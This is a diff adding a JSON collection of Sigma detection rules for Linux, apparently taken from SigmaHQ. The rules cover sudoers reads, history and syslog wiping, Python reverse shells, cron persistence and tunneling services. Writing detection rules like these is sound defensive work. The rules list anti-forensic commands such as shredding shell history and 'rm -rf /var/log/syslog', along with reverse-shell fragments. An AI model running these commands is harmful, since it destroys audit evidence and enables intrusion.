@@ -1,0 +1,1818 @@
+[
+ {
+  "id": "0f79c4d2-4e1f-4683-9c36-b5469a665e06",
+  "title": "Access of Sudoers File Content",
+  "status": "test",
+  "description": "Detects the execution of a text-based file access or inspection utilities to read the content of /etc/sudoers in order to potentially list all users that have sudo rights.",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2022-06-20",
+  "modified": "2025-06-04",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1592.004"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: \u23ce   - /cat \u23ce   - /ed \u23ce   - /egrep \u23ce   - /emacs \u23ce   - /fgrep \u23ce   - /grep \u23ce   - /head \u23ce   - /less \u23ce   - /more \u23ce   - /nano \u23ce   - /tail \u23ce   CommandLine|contains: ' /etc/sudoers' \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_susp_process_reading_sudoers.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_process_reading_sudoers.yml"
+ },
+ {
+  "id": "6a50f16c-3b7b-42d1-b081-0fdd3ba70a73",
+  "title": "User Added To Root/Sudoers Group Using Usermod",
+  "status": "test",
+  "description": "Detects usage of the \"usermod\" binary to add users add users to the root or suoders groups",
+  "author": "TuanLe (GTSC)",
+  "date": "2022-12-21",
+  "modified": "2022-12-21",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [],
+  "falsepositives": [
+   "Legitimate administrator activities"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /usermod \u23ce   CommandLine|contains: \u23ce   - -aG root \u23ce   - -aG sudoers \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_usermod_susp_group.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_usermod_susp_group.yml"
+ },
+ {
+  "id": "ca94a6db-8106-4737-9ed2-3e3bb826af0a",
+  "title": "Password Policy Discovery - Linux",
+  "status": "stable",
+  "description": "Detects password policy discovery commands",
+  "author": "\u00d6mer G\u00fcnal, oscd.community, Pawel Mazur",
+  "date": "2020-10-08",
+  "modified": "2024-12-01",
+  "level": "low",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1201"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection_files: \u23ce   type: PATH \u23ce   name: \u23ce   - /etc/login.defs \u23ce   - /etc/pam.d/auth \u23ce   - /etc/pam.d/common-account \u23ce   - /etc/pam.d/common-auth \u23ce   - /etc/pam.d/common-password \u23ce   - /etc/pam.d/system-auth \u23ce   - /etc/security/pwquality.conf \u23ce selection_chage: \u23ce   type: EXECVE \u23ce   a0: chage \u23ce   a1: \u23ce   - --list \u23ce   - -l \u23ce selection_passwd: \u23ce   type: EXECVE \u23ce   a0: passwd \u23ce   a1: \u23ce   - -S \u23ce   - --status \u23ce condition: 1 of selection_*",
+  "github_path": "auditd/lnx_auditd_password_policy_discovery.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/lnx_auditd_password_policy_discovery.yml"
+ },
+ {
+  "id": "f2bed782-994e-4f40-9cd5-518198cb3fba",
+  "title": "Linux Sudo Chroot Execution",
+  "status": "experimental",
+  "description": "Detects the execution of 'sudo' command with '--chroot' option, which is used to change the root directory for command execution.\nAttackers may use this technique to evade detection and execute commands in a modified environment.\nThis can be part of a privilege escalation strategy, as it allows the execution of commands with elevated privileges in a controlled environment as seen in CVE-2025-32463.\nWhile investigating, look out for unusual or unexpected use of 'sudo --chroot' in conjunction with other commands or scripts such as execution from temporary directories or unusual user accounts.",
+  "author": "Swachchhanda Shrawn Poudel (Nextron Systems)",
+  "date": "2025-10-02",
+  "modified": "2025-10-02",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1068"
+  ],
+  "falsepositives": [
+   "Legitimate administrative tasks or scripts that use 'sudo --chroot' for containerization, testing, or system management."
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /sudo \u23ce   CommandLine|contains: \u23ce   - ' --chroot ' \u23ce   - 'sudo -R ' \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_chroot_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_chroot_execution.yml"
+ },
+ {
+  "id": "fdc88d25-96fb-4b7c-9633-c0e417fdbd4e",
+  "title": "Linux Command History Tampering",
+  "status": "test",
+  "description": "Detects commands that try to clear or tamper with the Linux command history.\nThis technique is used by threat actors in order to evade defenses and execute commands without them being recorded in files such as \"bash_history\" or \"zsh_history\".",
+  "author": "Patrick Bareiss",
+  "date": "2019-03-24",
+  "modified": "2024-04-17",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1070.003"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "keywords: \u23ce - cat /dev/null >*sh_history \u23ce - cat /dev/zero >*sh_history \u23ce - chattr +i*sh_history \u23ce - echo \"\" >*sh_history \u23ce - empty_bash_history \u23ce - export HISTFILESIZE=0 \u23ce - history -c \u23ce - history -w \u23ce - ln -sf /dev/null *sh_history \u23ce - ln -sf /dev/zero *sh_history \u23ce - rm *sh_history \u23ce - shopt -ou history \u23ce - shopt -uo history \u23ce - shred *sh_history \u23ce - truncate -s0 *sh_history \u23ce condition: keywords",
+  "github_path": "builtin/lnx_shell_clear_cmd_history.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_shell_clear_cmd_history.yml"
+ },
+ {
+  "id": "e09eb557-96d2-4de9-ba2d-30f712a5afd3",
+  "title": "Commands to Clear or Remove the Syslog - Builtin",
+  "status": "test",
+  "description": "Detects specific commands commonly used to remove or empty the syslog",
+  "author": "Max Altgelt (Nextron Systems)",
+  "date": "2021-09-10",
+  "modified": "2022-11-26",
+  "level": "high",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1565.001"
+  ],
+  "falsepositives": [
+   "Log rotation"
+  ],
+  "detection_yaml": "selection: \u23ce - rm /var/log/syslog \u23ce - rm -r /var/log/syslog \u23ce - rm -f /var/log/syslog \u23ce - rm -rf /var/log/syslog \u23ce - mv /var/log/syslog \u23ce - ' >/var/log/syslog' \u23ce - ' > /var/log/syslog' \u23ce falsepositives: \u23ce - /syslog. \u23ce condition: selection and not falsepositives",
+  "github_path": "builtin/lnx_clear_syslog.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_clear_syslog.yml"
+ },
+ {
+  "id": "eca5e022-d368-4043-98e5-9736fb01f72f",
+  "title": "Clear or Disable Kernel Ring Buffer Logs via Syslog Syscall",
+  "status": "experimental",
+  "description": "Detects the use of the `syslog` syscall with action code 5 (SYSLOG_ACTION_CLEAR),\n(4 is SYSLOG_ACTION_READ_CLEAR and 6 is SYSLOG_ACTION_CONSOLE_OFF) which clears the kernel\nring buffer (dmesg logs). This can be used by attackers to hide traces after exploitation\nor privilege escalation. A common technique is running `dmesg -c`, which triggers this syscall internally.",
+  "author": "Milad Cheraghi",
+  "date": "2025-05-27",
+  "modified": "2025-12-05",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1685.006"
+  ],
+  "falsepositives": [
+   "System administrators or scripts that intentionally clear logs",
+   "Debugging scripts"
+  ],
+  "detection_yaml": "selection: \u23ce   type: SYSCALL \u23ce   SYSCALL: syslog \u23ce   a0: \u23ce   - 4 \u23ce   - 5 \u23ce   - 6 \u23ce condition: selection",
+  "github_path": "auditd/syscall/lnx_auditd_clean_disable_dmesg_logs_via_syslog.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/syscall/lnx_auditd_clean_disable_dmesg_logs_via_syslog.yml"
+ },
+ {
+  "id": "1182f3b3-e716-4efa-99ab-d2685d04360f",
+  "title": "History File Deletion",
+  "status": "test",
+  "description": "Detects events in which a history file gets deleted, e.g. the ~/bash_history to remove traces of malicious activity",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2022-06-20",
+  "modified": "2022-09-15",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1565.001"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: \u23ce   - /rm \u23ce   - /unlink \u23ce   - /shred \u23ce selection_history: \u23ce - CommandLine|contains: \u23ce   - /.bash_history \u23ce   - /.zsh_history \u23ce - CommandLine|endswith: \u23ce   - _history \u23ce   - .history \u23ce   - zhistory \u23ce condition: all of selection*",
+  "github_path": "process_creation/proc_creation_lnx_susp_history_delete.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_history_delete.yml"
+ },
+ {
+  "id": "d7821ff1-4527-4e33-9f84-d0d57fa2fb66",
+  "title": "Print History File Contents",
+  "status": "test",
+  "description": "Detects events in which someone prints the contents of history files to the commandline or redirects it to a file for reconnaissance",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2022-06-20",
+  "modified": "2022-09-15",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1592.004"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: \u23ce   - /cat \u23ce   - /head \u23ce   - /tail \u23ce   - /more \u23ce selection_history: \u23ce - CommandLine|contains: \u23ce   - /.bash_history \u23ce   - /.zsh_history \u23ce - CommandLine|endswith: \u23ce   - _history \u23ce   - .history \u23ce   - zhistory \u23ce condition: all of selection*",
+  "github_path": "process_creation/proc_creation_lnx_susp_history_recon.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_history_recon.yml"
+ },
+ {
+  "id": "eae8ce9f-bde9-47a6-8e79-f20d18419910",
+  "title": "Suspicious History File Operations - Linux",
+  "status": "test",
+  "description": "Detects commandline operations on shell history files",
+  "author": "Mikhail Larin, oscd.community",
+  "date": "2020-10-17",
+  "modified": "2022-11-28",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1552.003"
+  ],
+  "falsepositives": [
+   "Legitimate administrative activity",
+   "Legitimate software, cleaning hist file"
+  ],
+  "detection_yaml": "execve: \u23ce   type: EXECVE \u23ce history: \u23ce - .bash_history \u23ce - .zsh_history \u23ce - .zhistory \u23ce - .history \u23ce - .sh_history \u23ce - fish_history \u23ce condition: execve and history",
+  "github_path": "auditd/execve/lnx_auditd_susp_histfile_operations.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/execve/lnx_auditd_susp_histfile_operations.yml"
+ },
+ {
+  "id": "55e862a8-dd9c-4651-807a-f21fcad56716",
+  "title": "Python One-Liners with Base64 Decoding - Linux",
+  "status": "experimental",
+  "description": "Detects the use of Python's base64 decoding functions in command line executions on Linux systems.\nMalicious scripts often use python one-liners to decode and execute base64-encoded payloads, which is a common technique for obfuscation and evasion.",
+  "author": "Hugh Ryan (HueCodes), Swachchhanda Shrawan Poudel (Nextron Systems)",
+  "date": "2026-03-09",
+  "modified": "2026-03-09",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1027.010",
+   "T1059.006"
+  ],
+  "falsepositives": [
+   "Legitimate use of Python for decoding data, which is uncommon in typical enterprise environments but possible in development or data analysis contexts."
+  ],
+  "detection_yaml": "selection_img: \u23ce   Image|contains: /python \u23ce selection_cli: \u23ce   CommandLine|contains|all: \u23ce   - import \u23ce   - base64 \u23ce   - ' -c' \u23ce   CommandLine|contains: \u23ce   - .decode \u23ce   - b16decode \u23ce   - b32decode \u23ce   - b32hexdecode \u23ce   - b64decode \u23ce   - b85decode \u23ce   - z85decode \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_python_base64_encoded_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_base64_encoded_execution.yml"
+ },
+ {
+  "id": "32e62bc7-3de0-4bb1-90af-532978fe42c0",
+  "title": "Python Reverse Shell Execution Via PTY And Socket Modules",
+  "status": "test",
+  "description": "Detects the execution of python with calls to the socket and pty module in order to connect and spawn a potential reverse shell.",
+  "author": "@d4ns4n_, Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2023-04-24",
+  "modified": "2024-11-04",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|contains: python \u23ce   CommandLine|contains|all: \u23ce   - ' -c ' \u23ce   - import \u23ce   - pty \u23ce   - socket \u23ce   - spawn \u23ce   - .connect \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_python_reverse_shell.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_reverse_shell.yml"
+ },
+ {
+  "id": "2d2f44ff-4611-4778-a8fc-323a0e9850cc",
+  "title": "Inline Python Execution - Spawn Shell Via OS System Library",
+  "status": "test",
+  "description": "Detects execution of inline Python code via the \"-c\" in order to call the \"system\" function from the \"os\" library, and spawn a shell.",
+  "author": "Li Ling, Andy Parkidomo, Robert Rakowski, Blake Hartstein (Bloomberg L.P.)",
+  "date": "2024-09-02",
+  "modified": "2024-09-02",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1059"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection_img: \u23ce - Image|endswith: \u23ce   - /python \u23ce   - /python2 \u23ce   - /python3 \u23ce - Image|contains: \u23ce   - /python2. \u23ce   - /python3. \u23ce selection_cli: \u23ce   CommandLine|contains|all: \u23ce   - ' -c ' \u23ce   - os.system( \u23ce   CommandLine|contains: \u23ce   - /bin/bash \u23ce   - /bin/dash \u23ce   - /bin/fish \u23ce   - /bin/sh \u23ce   - /bin/zsh \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_python_shell_os_system.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_shell_os_system.yml"
+ },
+ {
+  "id": "3f0f5957-04f8-4792-ad89-192b0303bde6",
+  "title": "Python WebServer Execution - Linux",
+  "status": "experimental",
+  "description": "Detects the execution of Python web servers via command line interface (CLI).\nAfter gaining access to target systems, adversaries may use Python's built-in HTTP server modules to quickly establish a web server without requiring additional software.\nThis technique is commonly used in post-exploitation scenarios as it provides a simple method for transferring files between the compromised host and attacker-controlled systems.",
+  "author": "Mohamed LAKRI",
+  "date": "2025-10-17",
+  "modified": "2025-10-17",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1048.003"
+  ],
+  "falsepositives": [
+   "Testing or development activity"
+  ],
+  "detection_yaml": "selection_img: \u23ce - Image|endswith: \u23ce   - /python \u23ce   - /python2 \u23ce   - /python3 \u23ce - Image|contains: \u23ce   - /python2. \u23ce   - /python3. \u23ce selection_module: \u23ce   CommandLine|contains: \u23ce   - http.server \u23ce   - SimpleHTTPServer \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_python_http_server_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_http_server_execution.yml"
+ },
+ {
+  "id": "c4042d54-110d-45dd-a0e1-05c47822c937",
+  "title": "Python Spawning Pretty TTY Via PTY Module",
+  "status": "test",
+  "description": "Detects a python process calling to the PTY module in order to spawn a pretty tty which could be indicative of potential reverse shell activity.",
+  "author": "Nextron Systems",
+  "date": "2022-06-03",
+  "modified": "2024-11-04",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1059"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection_img: \u23ce - Image|endswith: \u23ce   - /python \u23ce   - /python2 \u23ce   - /python3 \u23ce - Image|contains: \u23ce   - /python2. \u23ce   - /python3. \u23ce selection_cli_import: \u23ce   CommandLine|contains: \u23ce   - import pty \u23ce   - 'from pty ' \u23ce selection_cli_spawn: \u23ce   CommandLine|contains: spawn \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_python_pty_spawn.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_pty_spawn.yml"
+ },
+ {
+  "id": "8737b7f6-8df3-4bb7-b1da-06019b99b687",
+  "title": "Shell Invocation Via Ssh - Linux",
+  "status": "test",
+  "description": "Detects the use of the \"ssh\" utility to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments.",
+  "author": "Li Ling, Andy Parkidomo, Robert Rakowski, Blake Hartstein (Bloomberg L.P.)",
+  "date": "2024-08-29",
+  "modified": "2024-08-29",
+  "level": "high",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1059"
+  ],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection_img: \u23ce   Image|endswith: /ssh \u23ce   CommandLine|contains: \u23ce   - ProxyCommand=; \u23ce   - permitlocalcommand=yes \u23ce   - localhost \u23ce selection_cli: \u23ce   CommandLine|contains: \u23ce   - /bin/bash \u23ce   - /bin/dash \u23ce   - /bin/fish \u23ce   - /bin/sh \u23ce   - /bin/zsh \u23ce   - sh 0<&2 1>&2 \u23ce   - sh 1>&2 0<&2 \u23ce condition: all of selection_*",
+  "github_path": "process_creation/proc_creation_lnx_ssh_shell_execution.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_ssh_shell_execution.yml"
+ },
+ {
+  "id": "c2e234de-03a3-41e1-b39a-1e56dc17ba67",
+  "title": "Remove Scheduled Cron Task/Job",
+  "status": "test",
+  "description": "Detects usage of the 'crontab' utility to remove the current crontab.\nThis is a common occurrence where cryptocurrency miners compete against each other by removing traces of other miners to hijack the maximum amount of resources possible",
+  "author": "Nasreddine Bencherchali (Nextron Systems)",
+  "date": "2022-09-15",
+  "modified": "2022-09-15",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [],
+  "falsepositives": [
+   "Unknown"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: crontab \u23ce   CommandLine|contains: ' -r' \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_crontab_removal.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_crontab_removal.yml"
+ },
+ {
+  "id": "6b14bac8-3e3a-4324-8109-42f0546a347f",
+  "title": "Scheduled Cron Task/Job - Linux",
+  "status": "test",
+  "description": "Detects abuse of the cron utility to perform task scheduling for initial or recurring execution of malicious code. Detection will focus on crontab jobs uploaded from the tmp folder.",
+  "author": "Alejandro Ortuno, oscd.community",
+  "date": "2020-10-06",
+  "modified": "2022-11-27",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1053.003"
+  ],
+  "falsepositives": [
+   "Legitimate administration activities"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: crontab \u23ce   CommandLine|contains: /tmp/ \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_schedule_task_job_cron.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_schedule_task_job_cron.yml"
+ },
+ {
+  "id": "af202fd3-7bff-4212-a25a-fb34606cfcbe",
+  "title": "Modifying Crontab",
+  "status": "test",
+  "description": "Detects suspicious modification of crontab file.",
+  "author": "Pawel Mazur",
+  "date": "2022-04-16",
+  "modified": "2022-04-16",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "cron",
+  "subfolder": "builtin",
+  "technique_ids": [
+   "T1053.003"
+  ],
+  "falsepositives": [
+   "Legitimate modification of crontab"
+  ],
+  "detection_yaml": "keywords: \u23ce - REPLACE \u23ce condition: keywords",
+  "github_path": "builtin/cron/lnx_cron_crontab_file_modification.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/cron/lnx_cron_crontab_file_modification.yml"
+ },
+ {
+  "id": "403ed92c-b7ec-4edd-9947-5b535ee12d46",
+  "title": "Crontab Enumeration",
+  "status": "test",
+  "description": "Detects usage of crontab to list the tasks of the user",
+  "author": "Joseliyo Sanchez, @Joseliyo_Jstnk",
+  "date": "2023-06-02",
+  "modified": "2023-06-02",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1007"
+  ],
+  "falsepositives": [
+   "Legitimate use of crontab"
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /crontab \u23ce   CommandLine|contains: ' -l' \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_crontab_enumeration.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_crontab_enumeration.yml"
+ },
+ {
+  "id": "6c4e2f43-d94d-4ead-b64d-97e53fa2bd05",
+  "title": "New Cron File Created",
+  "status": "experimental",
+  "description": "Detects the creation of cron files in Cron directories, which could indicate potential persistence mechanisms being established by an attacker.\nNote that not all cron file creations are malicious - legitimate system administration activities and software installations may also create cron files.\nThis detection should be investigated in context, considering factors such as the user creating the file, the timing of creation, and the contents of the cron job.\nFocus investigation on unexpected cron files created by non-administrative users or during suspicious timeframes.\nAdditionally, it is recommended to review the contents of the newly created cron files to assess their intent.\nFurthermore, it is suggested to baseline normal cron file creation and apply additional filters to reduce false positives based on the specific environment.",
+  "author": "Roberto Rodriguez (Cyb3rWard0g), OTR (Open Threat Research), MSTIC",
+  "date": "2021-10-15",
+  "modified": "2026-04-28",
+  "level": "low",
+  "logsource_category": "file_event",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "file_event",
+  "technique_ids": [
+   "T1053.003"
+  ],
+  "falsepositives": [
+   "Legitimate administrative tasks, package managers, containers, configuration management tools, cloud agents, or system maintenance operations might cause false positives. Apply baselining before deployment."
+  ],
+  "detection_yaml": "selection_cron_dirs: \u23ce   TargetFilename|startswith: \u23ce   - /etc/cron.d/ \u23ce   - /etc/cron.daily/ \u23ce   - /etc/cron.hourly/ \u23ce   - /etc/cron.monthly/ \u23ce   - /etc/cron.weekly/ \u23ce   - /var/spool/cron/crontabs/ \u23ce   - /var/spool/cron/root \u23ce selection_cron_special_files: \u23ce   TargetFilename|contains: \u23ce   - /etc/cron.allow \u23ce   - /etc/cron.deny \u23ce   - /etc/crontab \u23ce filter_optional_legit_cron: \u23ce   TargetFilename: \u23ce   - /etc/cron.daily/apt \u23ce   - /etc/cron.daily/dpkg \u23ce   - /etc/cron.daily/passwd \u23ce   - /etc/crontabs/root \u23ce condition: 1 of selection_* and not 1 of filter_optional_*",
+  "github_path": "file_event/file_event_lnx_susp_cron_file_created.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_cron_file_created.yml"
+ },
+ {
+  "id": "c4568f5d-131f-4e78-83d4-45b2da0ec4f1",
+  "title": "Communication To LocaltoNet Tunneling Service Initiated - Linux",
+  "status": "test",
+  "description": "Detects an executable initiating a network connection to \"LocaltoNet\" tunneling sub-domains.\nLocaltoNet is a reverse proxy that enables localhost services to be exposed to the Internet.\nAttackers have been seen to use this service for command-and-control activities to bypass MFA and perimeter controls.",
+  "author": "Andreas Braathen (mnemonic.io)",
+  "date": "2024-06-17",
+  "modified": "2024-06-17",
+  "level": "high",
+  "logsource_category": "network_connection",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "network_connection",
+  "technique_ids": [
+   "T1090",
+   "T1102",
+   "T1572"
+  ],
+  "falsepositives": [
+   "Legitimate use of the LocaltoNet service."
+  ],
+  "detection_yaml": "selection: \u23ce   DestinationHostname|endswith: \u23ce   - .localto.net \u23ce   - .localtonet.com \u23ce   Initiated: 'true' \u23ce condition: selection",
+  "github_path": "network_connection/net_connection_lnx_domain_localtonet_tunnel.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_domain_localtonet_tunnel.yml"
+ },
+ {
+  "id": "19bf6fdb-7721-4f3d-867f-53467f6a5db6",
+  "title": "Communication To Ngrok Tunneling Service - Linux",
+  "status": "test",
+  "description": "Detects an executable accessing an ngrok tunneling endpoint, which could be a sign of forbidden exfiltration of data exfiltration by malicious actors",
+  "author": "Florian Roth (Nextron Systems)",
+  "date": "2022-11-03",
+  "modified": "2022-11-03",
+  "level": "high",
+  "logsource_category": "network_connection",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "network_connection",
+  "technique_ids": [
+   "T1090",
+   "T1102",
+   "T1567",
+   "T1568.002",
+   "T1572"
+  ],
+  "falsepositives": [
+   "Legitimate use of ngrok"
+  ],
+  "detection_yaml": "selection: \u23ce   DestinationHostname|contains: \u23ce   - tunnel.us.ngrok.com \u23ce   - tunnel.eu.ngrok.com \u23ce   - tunnel.ap.ngrok.com \u23ce   - tunnel.au.ngrok.com \u23ce   - tunnel.sa.ngrok.com \u23ce   - tunnel.jp.ngrok.com \u23ce   - tunnel.in.ngrok.com \u23ce condition: selection",
+  "github_path": "network_connection/net_connection_lnx_ngrok_tunnel.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_ngrok_tunnel.yml"
+ },
+ {
+  "id": "31545105-3444-4584-bebf-c466353230d2",
+  "title": "Touch Suspicious Service File",
+  "status": "test",
+  "description": "Detects usage of the \"touch\" process in service file.",
+  "author": "Joseliyo Sanchez, @Joseliyo_Jstnk",
+  "date": "2023-01-11",
+  "modified": "2023-01-11",
+  "level": "medium",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1070.006"
+  ],
+  "falsepositives": [
+   "Admin changing date of files."
+  ],
+  "detection_yaml": "selection: \u23ce   Image|endswith: /touch \u23ce   CommandLine|contains: ' -t ' \u23ce   CommandLine|endswith: .service \u23ce condition: selection",
+  "github_path": "process_creation/proc_creation_lnx_touch_susp.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_touch_susp.yml"
+ },
+ {
+  "id": "1bac86ba-41aa-4f62-9d6b-405eac99b485",
+  "title": "Systemd Service Creation",
+  "status": "test",
+  "description": "Detects a creation of systemd services which could be used by adversaries to execute malicious code.",
+  "author": "Pawel Mazur",
+  "date": "2022-02-03",
+  "modified": "2022-02-06",
+  "level": "medium",
+  "logsource_category": "",
+  "logsource_product": "linux",
+  "logsource_service": "auditd",
+  "subfolder": "auditd",
+  "technique_ids": [
+   "T1543.002"
+  ],
+  "falsepositives": [
+   "Admin work like legit service installs."
+  ],
+  "detection_yaml": "path: \u23ce   type: PATH \u23ce   nametype: CREATE \u23ce name_1: \u23ce   name|startswith: \u23ce   - /usr/lib/systemd/system/ \u23ce   - /etc/systemd/system/ \u23ce name_2: \u23ce   name|contains: /.config/systemd/user/ \u23ce condition: path and 1 of name_*",
+  "github_path": "auditd/path/lnx_auditd_systemd_service_creation.yml",
+  "url": "https://github.com/SigmaHQ/sigma/blob/master/rules/linux/auditd/path/lnx_auditd_systemd_service_creation.yml"
+ },
+ {
+  "id": "3e102cd9-a70d-4a7a-9508-403963092f31",
+  "title": "Linux Network Service Scanning Tools Execution",
+  "status": "test",
+  "description": "Detects execution of network scanning and reconnaisance tools. These tools can be used for the enumeration of local or remote network services for example.",
+  "author": "Alejandro Ortuno, oscd.community, Georg Lauenstein (sure[secure])",
+  "date": "2020-10-21",
+  "modified": "2024-09-19",
+  "level": "low",
+  "logsource_category": "process_creation",
+  "logsource_product": "linux",
+  "logsource_service": "",
+  "subfolder": "process_creation",
+  "technique_ids": [
+   "T1046"
+  ],
